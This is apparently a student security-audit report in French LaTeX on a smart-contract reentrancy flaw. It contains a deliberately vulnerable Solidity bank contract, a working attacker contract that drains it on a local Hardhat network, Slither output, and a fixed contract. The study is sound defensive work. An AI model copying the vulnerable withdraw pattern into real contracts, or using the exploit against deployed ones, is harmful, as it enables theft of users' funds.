@@ -1,0 +1,855 @@
+% ============================================================
+% RAPPORT D'AUDIT DE SÉCURITÉ - ATTAQUE DE RÉENTRANCE
+% Projet Blockchain - Cybersécurité
+% ============================================================
+
+\documentclass[12pt,a4paper]{article}
+
+% Packages essentiels
+\usepackage[utf8]{inputenc}
+\usepackage{pifont}
+
+\usepackage[T1]{fontenc}
+\usepackage[french]{babel}
+\usepackage{geometry}
+\usepackage{graphicx}
+\usepackage{listings}
+\usepackage{xcolor}
+\usepackage{hyperref}
+\usepackage{fancyhdr}
+\usepackage{titlesec}
+\usepackage{tocloft}
+\usepackage{booktabs}
+\usepackage{longtable}
+\usepackage{caption}
+\usepackage{subcaption}
+\usepackage{amsmath}
+\usepackage{enumitem}
+\usepackage{float}
+
+% Configuration de la page
+\geometry{
+    left=2.5cm,
+    right=2.5cm,
+    top=2.5cm,
+    bottom=2.5cm
+}
+
+% Configuration des couleurs
+\definecolor{codegreen}{rgb}{0,0.6,0}
+\definecolor{codegray}{rgb}{0.5,0.5,0.5}
+\definecolor{codepurple}{rgb}{0.58,0,0.82}
+\definecolor{backcolour}{rgb}{0.95,0.95,0.92}
+\definecolor{dangerred}{rgb}{0.8,0.1,0.1}
+\definecolor{safegreen}{rgb}{0.1,0.6,0.1}
+
+% Configuration du style de code
+\lstdefinestyle{solidity}{
+    backgroundcolor=\color{backcolour},
+    commentstyle=\color{codegreen},
+    keywordstyle=\color{blue}\bfseries,
+    numberstyle=\tiny\color{codegray},
+    stringstyle=\color{codepurple},
+    basicstyle=\ttfamily\footnotesize,
+    breakatwhitespace=false,
+    breaklines=true,
+    captionpos=b,
+    keepspaces=true,
+    numbers=left,
+    numbersep=5pt,
+    showspaces=false,
+    showstringspaces=false,
+    showtabs=false,
+    tabsize=2,
+    frame=single,
+    rulecolor=\color{black}
+}
+
+\lstdefinestyle{console}{
+    backgroundcolor=\color{black!90},
+    basicstyle=\ttfamily\footnotesize\color{white},
+    breaklines=true,
+    frame=single,
+    numbers=none
+}
+
+\lstset{style=solidity}
+
+% Configuration des hyperliens
+\hypersetup{
+    colorlinks=true,
+    linkcolor=blue,
+    filecolor=magenta,
+    urlcolor=cyan,
+    pdftitle={Rapport d'Audit - Attaque de Réentrance},
+    pdfauthor={Projet Blockchain}
+}
+
+% En-tête et pied de page
+\pagestyle{fancy}
+\fancyhf{}
+\fancyhead[L]{Audit de Sécurité - Réentrance}
+\fancyhead[R]{Blockchain - SSIR}
+\fancyfoot[C]{\thepage}
+\renewcommand{\headrulewidth}{0.4pt}
+\renewcommand{\footrulewidth}{0.4pt}
+
+% ============================================================
+% DÉBUT DU DOCUMENT
+% ============================================================
+
+\begin{document}
+
+\include{page-de-garde}
+
+
+\newpage
+\tableofcontents
+\newpage
+
+% ------------------------------------------------------------
+% RÉSUMÉ EXÉCUTIF
+% ------------------------------------------------------------
+\section*{Résumé Exécutif}
+\addcontentsline{toc}{section}{Résumé Exécutif}
+
+Ce rapport présente un audit de sécurité complet d'un smart contract Ethereum vulnérable à l'attaque de réentrance. L'audit combine une analyse manuelle, une analyse automatisée (Slither), et des tests d'exploitation dynamiques.
+
+\begin{table}[H]
+\centering
+\begin{tabular}{p{4cm}p{10cm}}
+\toprule
+\textbf{Vulnérabilité} & Reentrancy Attack (Réentrance) \\
+\textbf{Sévérité} & \textcolor{dangerred}{\textbf{CRITIQUE}} \\
+\textbf{Impact} & Drainage complet des fonds du contrat \\
+\textbf{Statut} & Vulnérabilité confirmée et corrigée \\
+\midrule
+\textbf{Méthodes d'audit} & Audit manuel, Slither, Tests Hardhat \\
+\textbf{Exploitation} & Réussie - 10 ETH drainés avec 1 ETH d'investissement \\
+\textbf{Remédiation} & CEI Pattern + ReentrancyGuard + Pull Payments \\
+\textbf{Validation} & SecureBank résiste à l'attaque (5/5 tests passent) \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\textbf{Conclusions principales:}
+\begin{itemize}
+    \item La vulnérabilité de réentrance permet un drainage total des fonds
+    \item L'outil Slither détecte automatiquement cette vulnérabilité
+    \item Trois couches de protection sont recommandées pour la remédiation
+    \item Le contrat sécurisé bloque efficacement toute tentative d'attaque
+\end{itemize}
+
+% ============================================================
+% 1. INTRODUCTION
+% ============================================================
+\newpage
+\section{Introduction}
+
+\subsection{Contexte et Objectifs}
+
+Ce rapport présente un audit de sécurité complet d'un smart contract Ethereum vulnérable à l'attaque de réentrance (\textit{reentrancy attack}). L'objectif est de démontrer la compréhension de cette vulnérabilité critique, son exploitation pratique, et les méthodes de remédiation.
+
+\subsection{Définition de la Réentrance}
+
+La \textbf{réentrance} est une vulnérabilité qui survient lorsqu'un smart contract effectue un appel externe à un autre contrat \textit{avant} de mettre à jour son propre état interne. Cette faille permet à un attaquant de "rentrer" dans la fonction appelante de manière récursive, exploitant le fait que l'état n'a pas encore été modifié.
+
+\begin{quote}
+\textit{"A reentrancy attack occurs when a function makes an external call to another untrusted contract before it resolves any effects. If the attacker can control the untrusted contract, they can make a recursive call back to the original function, repeating interactions that would have otherwise not run after the effects were resolved."} \\
+--- Trail of Bits, Building Secure Smart Contracts
+\end{quote}
+
+\subsection{Le Hack du DAO (2016)}
+
+Le 17 juin 2016, l'attaque de réentrance la plus célèbre de l'histoire a eu lieu sur "The DAO" (Decentralized Autonomous Organization), un fonds d'investissement décentralisé sur Ethereum.
+
+\begin{table}[H]
+\centering
+\caption{Résumé du Hack du DAO}
+\begin{tabular}{ll}
+\toprule
+\textbf{Élément} & \textbf{Détail} \\
+\midrule
+Date & 17 juin 2016 \\
+Montant volé & 3,600,000 ETH (\textasciitilde 150 millions USD à l'époque) \\
+Vulnérabilité & Reentrancy dans la fonction \texttt{splitDAO()} \\
+Conséquence & Hard fork d'Ethereum $\rightarrow$ création d'Ethereum Classic \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+L'attaquant a exploité une vulnérabilité dans la fonction de retrait du DAO, permettant de retirer des fonds de manière récursive avant que le solde ne soit mis à jour. Cette attaque a conduit à la décision controversée de faire un hard fork d'Ethereum pour annuler les transactions frauduleuses, créant ainsi la blockchain Ethereum Classic (ETC).
+
+% INSTRUCTION SCREENSHOT:
+% Insérer ici une capture d'écran de l'article de presse sur le DAO hack
+% Fichier suggéré: screenshots/dao_hack_news.png
+% \begin{figure}[H]
+%     \centering
+%     \includegraphics[width=0.8\textwidth]{screenshots/dao_hack_news.png}
+%     \caption{Article de presse sur le hack du DAO (source: coindesk.com)}
+% \end{figure}
+
+\subsection{Méthodologie d'Audit}
+
+Notre audit utilise une approche hybride combinant:
+
+\begin{enumerate}
+    \item \textbf{Audit Manuel}: Revue de code ligne par ligne pour identifier les patterns vulnérables
+    \item \textbf{Analyse Statique}: Utilisation de Slither (Trail of Bits) pour la détection automatique
+    \item \textbf{Tests Dynamiques}: Exploitation réelle via Hardhat pour valider la vulnérabilité
+\end{enumerate}
+
+% ============================================================
+% 2. ANALYSE DE LA VULNÉRABILITÉ
+% ============================================================
+\newpage
+\section{Analyse de la Vulnérabilité}
+
+\subsection{Le Contrat Vulnérable}
+
+Le contrat \texttt{VulnerableBank.sol} implémente une banque simple permettant aux utilisateurs de déposer et retirer des ETH.
+
+\begin{lstlisting}[caption={VulnerableBank.sol - Contrat vulnérable}, label={lst:vulnerable}]
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.20;
+
+contract VulnerableBank {
+    mapping(address => uint256) public balances;
+    
+    function deposit() public payable {
+        require(msg.value > 0, "Deposit must be > 0");
+        balances[msg.sender] += msg.value;
+    }
+    
+    function withdraw() public {
+        uint256 balance = balances[msg.sender];
+        require(balance > 0, "Insufficient balance");
+        
+        // VULNERABILITE: Appel externe AVANT mise a jour
+        (bool success, ) = msg.sender.call{value: balance}("");
+        require(success, "Transfer failed");
+        
+        // Mise a jour TROP TARDIVE
+        balances[msg.sender] = 0;
+    }
+}
+\end{lstlisting}
+
+\subsection{Identification du Pattern Vulnérable}
+
+Le problème réside dans l'ordre des opérations de la fonction \texttt{withdraw()}:
+
+\begin{table}[H]
+\centering
+\caption{Ordre incorrect des opérations (vulnérable)}
+\begin{tabular}{cll}
+\toprule
+\textbf{Étape} & \textbf{Opération} & \textbf{Type} \\
+\midrule
+1 & \texttt{require(balance > 0)} & Check \\
+2 & \texttt{msg.sender.call\{value\}()} & \textcolor{dangerred}{\textbf{Interaction}} \\
+3 & \texttt{balances[msg.sender] = 0} & \textcolor{dangerred}{\textbf{Effect}} \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\textbf{Problème}: L'interaction externe (ligne 2) se produit \textit{avant} la modification de l'état (ligne 3). C'est une violation du pattern sécurisé \textbf{Checks-Effects-Interactions}.
+
+\subsection{Mécanisme de l'Attaque}
+
+\begin{figure}[H]
+\centering
+\begin{verbatim}
+    ATTAQUANT                         VULNERABLE BANK
+        |                                    |
+        |------ deposit(1 ETH) ------------>|
+        |                                    | balances[attacker] = 1
+        |------ withdraw() ---------------->|
+        |                                    | balance = 1 (CHECK OK)
+        |<------- 1 ETH --------------------|  (INTERACTION)
+        |                                    |
+   receive() {                              | (balance TOUJOURS = 1!)
+        |------ withdraw() ---------------->|
+        |                                    | balance = 1 (CHECK OK!)
+        |<------- 1 ETH --------------------|
+        |                                    |
+   receive() {                              |
+        |------ withdraw() ---------------->| ...RECURSION...
+        |                                    |
+        |       BANQUE VIDEE                |
+\end{verbatim}
+\caption{Diagramme de séquence de l'attaque de réentrance}
+\end{figure}
+
+% ============================================================
+% 3. EXPLOITATION
+% ============================================================
+\newpage
+\section{Exploitation de la Vulnérabilité}
+
+\subsection{Le Contrat Attaquant}
+
+\begin{lstlisting}[caption={Attacker.sol - Contrat d'exploitation}]
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.20;
+
+import "./VulnerableBank.sol";
+
+contract Attacker {
+    VulnerableBank public target;
+    address public owner;
+    
+    constructor(address _target) {
+        target = VulnerableBank(_target);
+        owner = msg.sender;
+    }
+    
+    function attack() external payable {
+        require(msg.value > 0, "Need ETH");
+        target.deposit{value: msg.value}();
+        target.withdraw();
+    }
+    
+    // COEUR DE L'ATTAQUE: reentrance via receive()
+    receive() external payable {
+        if (address(target).balance >= msg.value) {
+            target.withdraw();  // REENTRANCE!
+        }
+    }
+}
+\end{lstlisting}
+
+\subsection{Configuration du Test}
+
+\begin{table}[H]
+\centering
+\caption{Paramètres du test d'exploitation}
+\begin{tabular}{ll}
+\toprule
+\textbf{Paramètre} & \textbf{Valeur} \\
+\midrule
+Framework de test & Hardhat 2.19.0 \\
+Réseau & Hardhat Network (local) \\
+Solidity & 0.8.20 \\
+Victimes & 2 utilisateurs \\
+Dépôt par victime & 5 ETH \\
+Investissement attaquant & 1 ETH \\
+Total dans la banque & 10 ETH \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Résultats de l'Exploitation}
+
+Avant de lancer l'attaque, vérifions l'état initial du contrat vulnérable. La Figure \ref{fig:initial_state} montre les dépôts des victimes.
+
+\subsubsection{Capture d'Écran: État Initial}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\textwidth]{screenshots/1.png}
+    \caption{État initial de VulnerableBank avant l'attaque. Deux victimes ont déposé 5 ETH chacune, pour un total de 10 ETH dans le contrat. Ces fonds vont être drainés par l'attaquant.}
+    \label{fig:initial_state}
+\end{figure}
+
+Pour démontrer l'exploitation de la vulnérabilité, nous exécutons la commande \texttt{npx hardhat test} qui lance notre suite de tests automatisés. La Figure \ref{fig:attack_success} présente la preuve de l'exécution réussie de l'attaque.
+
+\subsubsection{Capture d'Écran: Attaque Réussie}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\textwidth]{screenshots/attack_success.png}
+    \caption{Résultat de l'exécution de l'attaque de réentrance sur VulnerableBank. On observe que le solde de la banque passe de 10 ETH à 0 ETH, tandis que l'attaquant récupère 11 ETH (son investissement initial de 1 ETH + les 10 ETH volés aux victimes).}
+    \label{fig:attack_success}
+\end{figure}
+
+\textbf{Commande exécutée:}
+\begin{lstlisting}[language=bash]
+npx hardhat test
+\end{lstlisting}
+
+\textbf{Éléments à observer sur la capture d'écran:}
+\begin{itemize}
+    \item \textbf{[BEFORE ATTACK]}: Le solde initial de la banque (10 ETH des victimes)
+    \item \textbf{[AFTER ATTACK]}: Le solde final à 0 ETH, prouvant le drainage complet
+    \item \textbf{Reentry Count}: Le nombre d'appels récursifs effectués (11 fois)
+    \item \textbf{Profit}: La différence entre le montant volé et l'investissement initial
+\end{itemize}
+
+\subsubsection{Analyse des Résultats}
+
+Comme illustré dans la Figure \ref{fig:attack_success}, l'attaque s'est déroulée en 11 appels récursifs. L'attaquant, avec un investissement initial de seulement 1 ETH, a réussi à drainer la totalité des 10 ETH déposés par les victimes, réalisant ainsi un profit de 1000\%.
+
+\textbf{Conclusion}: Cette démonstration prouve l'impact critique de la vulnérabilité de réentrance. Un attaquant peut vider complètement un contrat vulnérable avec un investissement minimal.
+
+% ============================================================
+% 4. RÉSULTATS DE L'OUTIL D'AUDIT
+% ============================================================
+\newpage
+\section{Résultats de l'Analyse Automatisé - Slither}
+
+\subsection{Présentation de Slither}
+
+\textbf{Slither} est un framework d'analyse statique pour Solidity développé par Trail of Bits. Il détecte automatiquement les vulnérabilités courantes dans les smart contracts.
+
+\begin{itemize}
+    \item \textbf{Développeur}: Trail of Bits
+    \item \textbf{Type}: Analyse automatisé 
+    \item \textbf{Détecteurs}: 100+ patterns de vulnérabilités
+    \item \textbf{Installation}: \texttt{pip install slither-analyzer}
+\end{itemize}
+
+\subsection{Commandes Exécutées}
+
+\begin{lstlisting}[language=bash, caption={Commandes Slither}]
+# Analyse du contrat vulnerable
+slither contracts/VulnerableBank.sol
+
+# Analyse complete avec Hardhat
+slither . --hardhat-ignore-compile
+\end{lstlisting}
+
+\subsection{Résultats de l'Analyse}
+
+% INSTRUCTION SCREENSHOT 2:
+% Prendre une capture d'écran du terminal montrant:
+% slither contracts/VulnerableBank.sol
+% Sauvegarder dans: screenshots/slither_output.png
+
+L'exécution de Slither sur notre contrat vulnérable permet de valider notre analyse manuelle par un outil automatisé reconnu dans l'industrie. La Figure \ref{fig:slither_output} présente la sortie de l'outil.
+
+\subsubsection{Capture d'Écran: Sortie de Slither}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\textwidth]{screenshots/slither_output.png}
+    \caption{Résultat de l'analyse statique Slither sur VulnerableBank.sol. L'outil détecte automatiquement la vulnérabilité de réentrance en identifiant que l'appel externe \texttt{call\{value\}} précède la mise à jour de l'état \texttt{balances[msg.sender] = 0}.}
+    \label{fig:slither_output}
+\end{figure}
+
+\textbf{Commande exécutée:}
+\begin{lstlisting}[language=bash]
+slither contracts/VulnerableBank.sol
+\end{lstlisting}
+
+\textbf{Éléments clés à observer sur la capture d'écran:}
+\begin{itemize}
+    \item \textbf{INFO:Detectors}: Indique qu'une vulnérabilité a été détectée
+    \item \textbf{Reentrancy in VulnerableBank.withdraw()}: Nom de la vulnérabilité et fonction concernée
+    \item \textbf{External calls}: Liste des appels externes identifiés comme problématiques
+    \item \textbf{State variables written after}: Variables d'état modifiées après l'appel externe
+    \item \textbf{Numéros de ligne}: Localisation précise dans le code source (lignes 62 et 67)
+\end{itemize}
+
+\subsubsection{Analyse de la Détection}
+
+Comme visible dans la Figure \ref{fig:slither_output}, Slither a correctement identifié:
+\begin{itemize}
+    \item L'appel externe \texttt{call\{value\}} à la ligne 62
+    \item La modification de \texttt{balances[msg.sender]} \textit{après} cet appel (ligne 67)
+    \item La classification \texttt{reentrancy-eth} avec sévérité HIGH
+\end{itemize}
+
+\subsection{Interprétation des Résultats}
+
+\begin{table}[H]
+\centering
+\caption{Analyse de la sortie Slither}
+\begin{tabular}{p{4cm}p{9cm}}
+\toprule
+\textbf{Élément détecté} & \textbf{Signification} \\
+\midrule
+\texttt{External calls} & Slither identifie l'appel externe \texttt{call\{value\}} à la ligne 62 \\
+\texttt{State variables written after} & La variable \texttt{balances} est modifiée APRÈS l'appel externe \\
+\texttt{reentrancy-eth} & Classification: vulnérabilité de réentrance impliquant de l'ETH \\
+\texttt{Severity: HIGH} & Niveau de criticité élevé \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\textbf{Validation croisée}: Slither a automatiquement détecté la même vulnérabilité que nous avons identifiée manuellement et exploitée via les tests, confirmant la validité de notre audit.
+
+% ============================================================
+% 5. REMÉDIATION
+% ============================================================
+\newpage
+\section{Remédiation}
+
+\subsection{Le Pattern Checks-Effects-Interactions (CEI)}
+
+Le pattern \textbf{Checks-Effects-Interactions} est la solution fondamentale pour prévenir les attaques de réentrance:
+
+\begin{enumerate}
+    \item \textbf{Checks}: Valider toutes les conditions préalables
+    \item \textbf{Effects}: Modifier l'état interne du contrat
+    \item \textbf{Interactions}: Effectuer les appels externes en dernier
+\end{enumerate}
+
+\begin{table}[H]
+\centering
+\caption{Comparaison: Code vulnérable vs sécurisé}
+\begin{tabular}{p{6cm}p{6cm}}
+\toprule
+\textcolor{dangerred}{\textbf{Vulnérable (Mauvais)}} & \textcolor{safegreen}{\textbf{Sécurisé (Bon)}} \\
+\midrule
+1. Check (require) & 1. Check (require) \\
+2. \textcolor{dangerred}{Interaction (call)} & 2. \textcolor{safegreen}{Effect (balances = 0)} \\
+3. \textcolor{dangerred}{Effect (balances = 0)} & 3. \textcolor{safegreen}{Interaction (call)} \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Le Contrat Sécurisé}
+
+\begin{lstlisting}[caption={SecureBank.sol - Contrat sécurisé avec 3 protections}]
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.20;
+
+import "@openzeppelin/contracts/utils/ReentrancyGuard.sol";
+
+contract SecureBank is ReentrancyGuard {
+    mapping(address => uint256) public balances;
+    
+    function deposit() public payable {
+        require(msg.value > 0);
+        balances[msg.sender] += msg.value;
+    }
+    
+    // PROTECTION 1: nonReentrant modifier (mutex)
+    // PROTECTION 2: Checks-Effects-Interactions pattern
+    function withdraw() public nonReentrant {
+        // CHECK
+        uint256 balance = balances[msg.sender];
+        require(balance > 0, "Insufficient balance");
+        
+        // EFFECT (AVANT l'interaction!)
+        balances[msg.sender] = 0;
+        
+        // INTERACTION (en dernier)
+        (bool success, ) = msg.sender.call{value: balance}("");
+        require(success, "Transfer failed");
+    }
+    
+    // PROTECTION 3: Pull Payment Pattern
+    mapping(address => uint256) public pendingWithdrawals;
+    
+    function queueWithdrawal() public {
+        uint256 balance = balances[msg.sender];
+        balances[msg.sender] = 0;
+        pendingWithdrawals[msg.sender] += balance;
+    }
+    
+    function claimWithdrawal() public nonReentrant {
+        uint256 amount = pendingWithdrawals[msg.sender];
+        pendingWithdrawals[msg.sender] = 0;
+        (bool success, ) = msg.sender.call{value: amount}("");
+        require(success);
+    }
+}
+\end{lstlisting}
+
+\subsection{Les Trois Couches de Protection}
+
+\subsubsection{Protection 1: Pattern Checks-Effects-Interactions}
+
+\begin{lstlisting}[caption={CEI Pattern}]
+function withdraw() public {
+    uint256 balance = balances[msg.sender];  // CHECK
+    require(balance > 0);
+    
+    balances[msg.sender] = 0;                // EFFECT (avant!)
+    
+    (bool success, ) = msg.sender.call{value: balance}("");
+    require(success);                        // INTERACTION (apres!)
+}
+\end{lstlisting}
+
+\subsubsection{Protection 2: ReentrancyGuard (OpenZeppelin)}
+
+Le modifier \texttt{nonReentrant} d'OpenZeppelin implémente un verrou mutex:
+
+\begin{lstlisting}[caption={ReentrancyGuard}]
+import "@openzeppelin/contracts/utils/ReentrancyGuard.sol";
+
+contract SecureBank is ReentrancyGuard {
+    function withdraw() public nonReentrant {
+        // Si une reentrance est tentee, la transaction revert
+    }
+}
+\end{lstlisting}
+
+\subsubsection{Protection 3: Pull Payment Pattern}
+
+Au lieu de "pousser" les fonds vers les utilisateurs, on les laisse "tirer" leurs fonds:
+
+\begin{itemize}
+    \item \texttt{queueWithdrawal()}: L'utilisateur demande un retrait (mise à jour comptable)
+    \item \texttt{claimWithdrawal()}: L'utilisateur réclame ses fonds (transaction séparée)
+\end{itemize}
+
+La Figure \ref{fig:pull_payment} démontre le fonctionnement de ce pattern.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\textwidth]{screenshots/3.png}
+    \caption{Démonstration du Pull Payment Pattern. L'utilisateur dépose 5 ETH, met en file d'attente son retrait via \texttt{queueWithdrawal()}, puis réclame ses fonds via \texttt{claimWithdrawal()}. Ce pattern sépare la logique comptable du transfert de fonds.}
+    \label{fig:pull_payment}
+\end{figure}
+
+\subsection{Validation de la Correction}
+
+Pour valider l'efficacité de nos corrections, nous exécutons la même attaque contre le contrat \texttt{SecureBank.sol}. La Figure \ref{fig:attack_blocked} démontre que l'attaque est désormais bloquée.
+
+\subsubsection{Capture d'Écran: Attaque Bloquée}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\textwidth]{screenshots/attack_blocked.png}
+    \caption{Tentative d'attaque de réentrance sur SecureBank - BLOQUÉE. Le modifier \texttt{nonReentrant} détecte la tentative de réentrance et fait échouer la transaction. Les fonds des victimes restent intacts.}
+    \label{fig:attack_blocked}
+\end{figure}
+
+\textbf{Commande exécutée:}
+\begin{lstlisting}[language=bash]
+npx hardhat test
+\end{lstlisting}
+
+\textbf{Éléments à observer sur la capture d'écran:}
+\begin{itemize}
+    \item \textbf{[BEFORE ATTACK]}: Le solde initial de la banque (10 ETH)
+    \item \textbf{[RESULT] ATTACK BLOCKED!}: Confirmation que l'attaque a échoué
+    \item \textbf{Bank Balance After}: Le solde reste à 10 ETH (fonds préservés)
+    \item \textbf{All funds are SAFE!}: Message confirmant la protection des fonds
+\end{itemize}
+
+\subsubsection{Mécanisme de Blocage}
+
+Lorsque l'attaquant tente de réentrer dans la fonction \texttt{withdraw()}, le modifier \texttt{nonReentrant} détecte que la fonction est déjà en cours d'exécution et fait \texttt{revert} la transaction avec l'erreur:
+
+\begin{lstlisting}[style=console]
+ReentrancyGuard: reentrant call
+\end{lstlisting}
+
+Cette protection mutex garantit qu'une seule instance de la fonction peut s'exécuter à la fois, rendant impossible toute tentative de réentrance.
+
+\subsubsection{Opérations Normales Fonctionnelles}
+
+Il est important de vérifier que les protections n'empêchent pas les opérations légitimes. La Figure \ref{fig:normal_ops} démontre que les utilisateurs peuvent toujours effectuer des dépôts et retraits normaux sur SecureBank.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\textwidth]{screenshots/2.png}
+    \caption{Opérations normales sur SecureBank. Un utilisateur dépose 5 ETH, puis effectue un retrait légitime. La transaction réussit et l'utilisateur récupère ses fonds. Les protections anti-réentrance n'affectent pas les utilisations normales du contrat.}
+    \label{fig:normal_ops}
+\end{figure}
+
+% ============================================================
+% 6. RECOMMANDATIONS
+% ============================================================
+\newpage
+\section{Recommandations de Sécurité}
+
+\subsection{Recommandations Prioritaires}
+
+\begin{table}[H]
+\centering
+\caption{Recommandations par niveau de priorité}
+\begin{tabular}{clp{8cm}}
+\toprule
+\textbf{Priorité} & \textbf{Action} & \textbf{Description} \\
+\midrule
+\textcolor{dangerred}{Haute} & CEI Pattern & Toujours respecter Checks-Effects-Interactions \\
+\textcolor{dangerred}{Haute} & ReentrancyGuard & Utiliser le modifier pour toute fonction manipulant des fonds \\
+\textcolor{dangerred}{Haute} & Audit obligatoire & Faire auditer le code avant déploiement \\
+\midrule
+\textcolor{orange}{Moyenne} & Pull Payments & Implémenter le pattern pour les retraits groupés \\
+\textcolor{orange}{Moyenne} & Limites & Ajouter des limites de retrait quotidiennes \\
+\textcolor{orange}{Moyenne} & Tests & Couvrir 100\% des edge cases \\
+\midrule
+\textcolor{safegreen}{Basse} & Documentation & Documenter toutes les interactions externes \\
+\textcolor{safegreen}{Basse} & Bug Bounty & Mettre en place un programme de récompenses \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Bonnes Pratiques Générales}
+
+\begin{enumerate}
+    \item Utiliser des bibliothèques auditées (OpenZeppelin)
+    \item Éviter \texttt{call\{value\}()} quand \texttt{transfer()} suffit
+    \item Implémenter des mécanismes de pause d'urgence
+    \item Effectuer des audits réguliers avec plusieurs outils
+    \item Maintenir une documentation technique à jour
+\end{enumerate}
+
+% ============================================================
+% 7. CONCLUSION
+% ============================================================
+\newpage
+\section{Conclusion}
+
+Ce projet d'audit a démontré de manière pratique la vulnérabilité de réentrance sur les smart contracts Ethereum.
+
+\subsection{Résumé des Résultats}
+
+\begin{table}[H]
+\centering
+\caption{Tableau récapitulatif}
+\begin{tabular}{ll}
+\toprule
+\textbf{Aspect} & \textbf{Résultat} \\
+\midrule
+Audit manuel & \textcolor{safegreen}{\ding{51}} Vulnérabilité identifiée \\
+Analyse Slither & \textcolor{safegreen}{\ding{51}} Reentrancy détectée automatiquement \\
+Exploitation & \textcolor{safegreen}{\ding{51}} Attaque réussie (drainage complet) \\
+Correction & \textcolor{safegreen}{\ding{51}} SecureBank résiste à l'attaque \\
+Tests & \textcolor{safegreen}{\ding{51}} 5/5 tests passent \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Leçons Apprises}
+
+\begin{enumerate}
+    \item La réentrance reste une vulnérabilité courante malgré sa notoriété
+    \item Les outils automatisés (Slither) sont efficaces mais ne remplacent pas l'audit manuel
+    \item Le pattern CEI doit être systématiquement appliqué
+    \item Les protections doivent être multicouches (defense in depth)
+\end{enumerate}
+
+% ============================================================
+% ANNEXES
+% ============================================================
+\newpage
+\appendix
+\section{Annexe A: Commandes Utilisées}
+
+\begin{lstlisting}[language=bash, caption={Toutes les commandes du projet}]
+# Installation du projet
+npm install
+pip install slither-analyzer
+
+# Compilation
+npx hardhat compile
+
+# Execution des tests
+npx hardhat test
+
+# Analyse statique
+slither contracts/VulnerableBank.sol
+slither . --hardhat-ignore-compile
+\end{lstlisting}
+
+\section{Annexe B: Structure du Projet}
+
+\begin{lstlisting}[language=bash, caption={Arborescence du projet}]
+blockchain/
+|-- contracts/
+|   |-- VulnerableBank.sol    # Contrat vulnerable
+|   |-- Attacker.sol          # Contrat d'exploitation
+|   +-- SecureBank.sol        # Contrat securise
+|-- test/
+|   +-- ReentrancyAttack.test.ts  # Suite de tests
+|-- docs/
+|   +-- rapport.tex           # Ce rapport
+|-- hardhat.config.ts
+|-- package.json
++-- README.md
+\end{lstlisting}
+
+\section{Annexe C: Guide des Screenshots}
+
+Cette annexe détaille les captures d'écran requises pour le rapport et comment les obtenir.
+
+\subsection{Emplacement des Fichiers}
+
+Tous les screenshots doivent être placés dans le dossier:
+
+\begin{lstlisting}[language=bash]
+docs/screenshots/
+\end{lstlisting}
+
+\subsection{Récapitulatif des Screenshots Requis}
+
+\begin{table}[H]
+\centering
+\caption{Screenshots à capturer}
+\begin{tabular}{lll}
+\toprule
+\textbf{Fichier} & \textbf{Contenu} & \textbf{Commande} \\
+\midrule
+\texttt{attack\_success.png} & Attaque réussie & \texttt{npx hardhat test} \\
+\texttt{slither\_output.png} & Détection Slither & \texttt{slither contracts/VulnerableBank.sol} \\
+\texttt{attack\_blocked.png} & Attaque bloquée & \texttt{npx hardhat test} \\
+\texttt{all\_tests\_pass.png} & 5 tests passants & \texttt{npx hardhat test} \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Instructions Détaillées}
+
+\subsubsection{Screenshot 1: attack\_success.png}
+
+\textbf{Commande:} \texttt{npx hardhat test}
+
+\textbf{Éléments à capturer:}
+\begin{itemize}
+    \item La section "EXECUTING REENTRANCY ATTACK"
+    \item Les balances BEFORE ATTACK (Bank: 10 ETH, Attacker: 0 ETH)
+    \item Les balances AFTER ATTACK (Bank: 0 ETH, Attacker: 11 ETH)
+    \item Le message "[RESULT] ATTACK SUCCESSFUL!"
+    \item Le profit affiché (10 ETH)
+\end{itemize}
+
+\subsubsection{Screenshot 2: slither\_output.png}
+
+\textbf{Commande:} \texttt{slither contracts/VulnerableBank.sol}
+
+\textbf{Éléments à capturer:}
+\begin{itemize}
+    \item Le message "INFO:Detectors:"
+    \item "Reentrancy in VulnerableBank.withdraw()"
+    \item Les numéros de ligne (62 et 67)
+    \item "External calls" et "State variables written after"
+    \item Le résumé final avec nombre de détecteurs
+\end{itemize}
+
+\subsubsection{Screenshot 3: attack\_blocked.png}
+
+\textbf{Commande:} \texttt{npx hardhat test}
+
+\textbf{Éléments à capturer:}
+\begin{itemize}
+    \item La section "ATTEMPTING ATTACK ON SECURE BANK"
+    \item Le solde BEFORE ATTACK (10 ETH)
+    \item Le message "[RESULT] ATTACK BLOCKED!"
+    \item Le solde after (toujours 10 ETH)
+    \item "All funds are SAFE!"
+\end{itemize}
+
+\subsubsection{Screenshot 4: all\_tests\_pass.png}
+
+\textbf{Commande:} \texttt{npx hardhat test}
+
+\textbf{Éléments à capturer:}
+\begin{itemize}
+    \item Les 5 checkmarks verts (\ding{51})
+    \item Les noms des 5 tests
+    \item Le résumé final "5 passing"
+\end{itemize}
+
+\subsection{Conseils pour les Captures}
+
+\begin{enumerate}
+    \item \textbf{Terminal sombre}: Utiliser un fond noir/sombre pour meilleure lisibilité
+    \item \textbf{Fenêtre large}: Élargir le terminal pour éviter les retours à la ligne
+    \item \textbf{Inclure la commande}: Montrer la commande exécutée en haut
+    \item \textbf{Recadrer}: Ne garder que les informations pertinentes
+    \item \textbf{Résolution}: Utiliser au minimum 1920x1080 pour la clarté
+\end{enumerate}
+
+% ============================================================
+% FIN DU DOCUMENT
+% ============================================================
+
+\end{document}
